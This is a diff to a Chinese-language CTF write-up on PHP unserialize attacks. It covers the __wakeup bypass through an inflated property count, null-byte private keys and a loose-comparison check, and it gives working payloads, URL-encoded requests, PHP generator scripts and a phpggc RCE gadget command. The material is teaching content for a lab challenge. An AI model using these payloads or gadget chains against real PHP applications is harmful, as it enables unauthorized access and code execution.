@@ -127,9 +127,20 @@ echo serialize($o);
 // O:4:"Name":2:{s:14:"\0Name\0username";s:5:"admin";s:14:"\0Name\0password";s:3:"100";}
 ```
 
-> **私有属性（private）的 key 必须带两个空字节**：`\0ClassName\0property`。
+> **私有属性（private）的 key 必须带类名加两个空字节**：`\0ClassName\0property`。
 > 即 `\0Name\0username`，长度按字节算：1(空) + 4(Name) + 1(空) + 8(username) = **14**。
 > 用双引号包字符串时 `\0` 会被解析成空字节，务必注意。
+
+> **⚠️ `\0` 与 `%00` 是同一个字节的两种写法（极易混淆，千万别混）**：
+> - 空字节就是 0x00。它在**两个场景**里长两种样：
+>   - 在 **PHP 双引号字符串** / 脚本源码里 → 写 `"\0"`（或 `"\x00"`），这是**真实的一个字节**。
+>   - 在 **URL / HTTP 请求**里 → 必须写 **`%00`**，因为原始空字节塞不进 URL。
+> - **结束就一条规矩：进 URL 用 `%00`，进 PHP 双引号串用 `\0`。** 拿到 URL 里照抄 `\0`（反斜杠+0 两个字符）是错的，那是两个普通字符，不是空字节。
+
+> **⚠️ `password` 的类型决定序列化输出（`i:` 还是 `s:`）**：
+> - 构造时给**整数**：`new Name('admin', 100)` → 序列化为 `i:100;`
+> - 构造时给**字符串**：`new Name('admin', '100')` → 序列化为 `s:3:"100"`
+> - **两者都能过 `__destruct` 里的 `!= 100` 宽松比较**。本题实际成功用的是整数 `i:100;`。
 
 ### 3.3 干扰：`__wakeup` 覆盖了我们的值
 
@@ -145,11 +156,27 @@ echo serialize($o);
 
 ### 3.5 最终 payload
 
+**字符串版（password 为 `"100"`）：**
+
 ```php
 O:4:"Name":3:{s:14:"\0Name\0username";s:5:"admin";s:14:"\0Name\0password";s:3:"100";}
 ```
 
-URL 编码后（`\0` → `%00`，`"` → `%22`，`:` → `%3A`，`{` → `%7B`，`}` → `%7D`，`;` → `%3B`）：
+**整数版（password 为 `100`，本题实际成功用这个）：**
+
+```php
+O:4:"Name":3:{s:14:"\0Name\0username";s:5:"admin";s:14:"\0Name\0password";i:100;}
+```
+
+> 两个版本的**唯一区别**是 password：`s:3:"100"`（字符串）vs `i:100;`（整数）。因 `!= 100` 是宽松比较，两者都能直接通过第一个判断。**建议：构造时用你实际想要的类型，序列化出来是什么就用什么，别混。**
+>
+> 你实际发成功的一条（空字节写成 `%00`，整串直接贴 URL）：
+> ```
+> ?select=O:4:"Name":3:{s:14:"%00Name%00username";s:5:"admin";s:14:"%00Name%00password";i:100;}
+> ```
+> 注意：这里 `%00` 直接写在串里、整串放进 URL 也是可以的，只要 PHP 解码后 `s:14` 的长度仍等于实际字节数（空字节算 1 字节）。但**标准做法**是写 `\0` 再整体 `rawurlencode`，让所有特殊字符统一编码，更不易错。
+
+URL 编码后（`%00` 表示空字节，`"` → `%22`，`:` → `%3A`，`{` → `%7B`，`}` → `%7D`，`;` → `%3B`）：
 
 ```
 ?select=O%3A4%3A%22Name%22%3A3%3A%7Bs%3A14%3A%22%00Name%00username%22%3Bs%3A5%3A%22admin%22%3Bs%3A14%3A%22%00Name%00password%22%3Bs%3A3%3A%22100%22%3B%7D
@@ -160,9 +187,9 @@ URL 编码后（`\0` → `%00`，`"` → `%22`，`:` → `%3A`，`{` → `%7B`�
 
 ### 3.6 流程验证
 
-1. `unserialize` → 属性个数 3 > 实际 2 → **跳过 `__wakeup`** → `username=admin`，`password="100"`
+1. `unserialize` → 属性个数 3 > 实际 2 → **跳过 `__wakeup`** → `username=admin`，`password=100`（整数）或 `"100"`（字符串）
 2. 对象销毁 → `__destruct`
-3. `"100" != 100` → false（宽松比较相等）→ 不 die
+3. `100 != 100`（或 `"100" != 100`）→ false（宽松比较相等）→ 不 die
 4. `"admin" === 'admin'` → true → `echo $flag` → `Syc{dog_dog_dog_dog}` ✅
 
 ---
@@ -218,7 +245,20 @@ O:4:"Name":2:{...}  →  O:4:"Name":3:{...}
 
 ### 5.3 宽松比较 `==` 绕过
 
-如本题 `!= 100`：传入字符串 `"100"`（或数字 `100`）都能通过。`==` 存在强制类型转换，而 `===` 严格，做题要区分。
+如本题 `!= 100`：传入字符串 `"100"`（`s:3:"100"`）或整数 `100`（`i:100;`）都可通过。`==` 存在强制类型转换，而 `===` 严格，做题要区分。
+
+> **重要**：`serialize` 输出什么类型，取决于你**构造时赋的值**。
+> `new Name('admin', 100)` → `i:100;`；`new Name('admin','100')` → `s:3:"100"`。
+> 对 `!= 100` 宽松比较，两者等价；但对 `===` 就有区别，做题看清判断用的是 `==` 还是 `===`。
+
+### 5.3.1 类名必须一致（`O:4:"Name"` 里的类名）
+
+序列化串里的类名决定 `unserialize` 生成**哪个类**的对象，从而决定**哪个类的 `__destruct`/`__wakeup` 被触发**：
+
+- `O:4:"Name"` → PHP 找已加载的 `Name` 类 → 实例化 `Name` 对象 → 销毁时触发 `Name::__destruct`（它的 `echo $flag` 才能跑）。
+- 类名写错（如 `Admin`）→ PHP 找不到该类 → 生成无方法的 `__PHP_Incomplete_Class`，**没有任何魔法方法**，flag 永远出不来。
+
+同理，**私有属性 key 里的类名也必须是 `Name`**：`\0Name\0username` 才能在 `unserialize` 时绑定到 `Name` 类的私有 `$username`。若写成 `\0username\0password`（漏类名且合拼两个属性），PHP 找不到属于 `Name` 的私有属性，**属性赋不进去**，`$username`/`$password` 保持默认值 `nonono`/`yesyes` → 触发 `NO!!!hacker!!!` 分支。
 
 ### 5.4 `__toString` 链（最常见）
 
@@ -336,24 +376,43 @@ phpggc Laravel/RCE1 'system id'
 <?php
 class Name {
     private $username = 'admin';
-    private $password = '100';
-    // 注意：不用写 __construct，直接赋属性即可
+    private $password = '100';   // 字符串 → serialize 出 s:3:"100"
+    // 注意：不用写 __construct / __destruct / __wakeup，
+    //       serialize() 只看类名+私有属性可见性/名字/值，不看魔法方法。
+    //       若带 __destruct，脚本结束会触发它去 echo $flag（未定义）而报错。
 }
 echo serialize(new Name());
-// 亲手改成 O:4:"Name":3:{...} 即可绕过 wakeup
-// 或者直接写死：
-// echo 'O:4:"Name":3:{s:14:"'."\0Name\0username".'";s:5:"admin";s:14:"'."\0Name\0password".'";s:3:"100";}';
+// 到手：O:4:"Name":2:{s:14:"\0Name\0username";s:5:"admin";s:14:"\0Name\0password";s:3:"100";}
+// 再把 :2: 改成 :3: 绕过 __wakeup
+?>
+```
+
+> **想要 `i:100;`（整数）？** 把属性改成 `private $password = 100;`（不带引号）即可。
+
+完整生成 + 编码 + 输出 URL 的版本（工作区 `payload_clean.php`）：
+
+```php
+<?php
+class Name {
+    private $username = 'admin';
+    private $password = '100';
+}
+$s = serialize(new Name());                          // :2:
+$s = preg_replace('/O:\d+:"Name":\d+:/', 'O:4:"Name":3:', $s);  // 绕 wakeup :3:
+echo rawurlencode($s) . "\n";                        // 空字节变 %00
 ?>
 ```
 
 在线/命令行生成并编码：
 
 ```bash
-# 生成 payload
+# 生成 payload（需本地 php）
 php -r 'class Name{private $u="admin";private $p="100";} echo serialize(new Name);'
 # URL 编码
 python3 -c "import urllib.parse;print(urllib.parse.quote('O:4:\"Name\":3:{...}'))"
 ```
+
+> **铁律**：先 `serialize`，再改属性个数（`:2:→:3:`），**最后** `rawurlencode`。顺序不能乱——编码放最后才能让 `\0` 统一变成 `%00`。最终一定用编码后的 `%00` 版发请求。
 
 ---
 
@@ -389,9 +448,11 @@ python3 -c "import urllib.parse;print(urllib.parse.quote('O:4:\"Name\":3:{...}')
 ```
 
 **核心口诀**：
-- 私有属性 key 带 `\0ClassName\0property`
-- `__wakeup` 可被属性个数 +1 绕过（低版本）
-- 宽松比较用 `"100"` 过 `!= 100`
+- 私有属性 key 带 `\0ClassName\0property`（**类名必须对**，否则属性绑不上、`__destruct` 不触发）
+- `O:4:"Name"` 里的类名决定生成哪个类的对象 → 触发哪个类的魔法方法
+- `__wakeup` 可被属性个数 +1（`:2:→:3:`）绕过（仅低版本 PHP）
+- 宽松比较：`"100"`（`s:`）和 `100`（`i:`）都能过 `!= 100`；`===` 则必须严格匹配
+- 进 URL 用 `%00`，进 PHP 双引号串用 `\0`（同一个字节两种写法）
 - 从 sink 反向推 POP 链
 - 无源码用内置类 gadget / `phpggc`
 
